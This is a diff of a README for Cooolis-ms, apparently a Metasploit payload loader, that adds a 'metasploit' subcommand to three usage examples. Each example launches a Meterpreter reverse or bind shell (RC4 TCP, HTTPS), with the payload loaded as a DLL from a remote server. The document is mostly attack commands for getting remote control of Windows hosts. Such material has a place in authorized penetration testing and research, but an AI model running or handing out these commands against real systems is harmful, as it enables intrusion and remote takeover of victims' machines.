@@ -96,19 +96,19 @@ Q&A : [是否支持RC4加密的Payload?](https://github.com/Rvn0xsy/Cooolis-ms/i
 - **windows/meterpreter/reverse_tcp_rc4：**
 
 ```
-Cooolis-ms.exe -p windows/meterpreter/reverse_tcp_rc4 -o LHOST=10.20.56.41,LPORT=8876,RC4PASSWORD=rc4_password,Format=dll -H 10.20.56.41 -P 8899
+Cooolis-ms.exe metasploit -p windows/meterpreter/reverse_tcp_rc4 -o LHOST=10.20.56.41,LPORT=8876,RC4PASSWORD=rc4_password,Format=dll -H 10.20.56.41 -P 8899
 ```
 
 - **windows/meterpreter_reverse_https**
 
 ```
-Cooolis-ms.exe -p windows/meterpreter_reverse_https -o LHOST=10.20.56.41,LPORT=8876,LURI=/api/,Format=dll -H 10.20.56.41 -P 8899
+Cooolis-ms.exe metasploit -p windows/meterpreter_reverse_https -o LHOST=10.20.56.41,LPORT=8876,LURI=/api/,Format=dll -H 10.20.56.41 -P 8899
 ```
 
 - **windows/meterpreter/bind_tcp_rc4**
 
 ```
-Cooolis-ms.exe -p windows/meterpreter/bind_tcp_rc4 -o RHOST=10.20.56.11,LPORT=8876,LURI=/api/,Format=dll -H 10.20.56.41 -P 8899
+Cooolis-ms.exe metasploit -p windows/meterpreter/bind_tcp_rc4 -o RHOST=10.20.56.11,LPORT=8876,LURI=/api/,Format=dll -H 10.20.56.41 -P 8899
 ```
 
 ## 关于其他
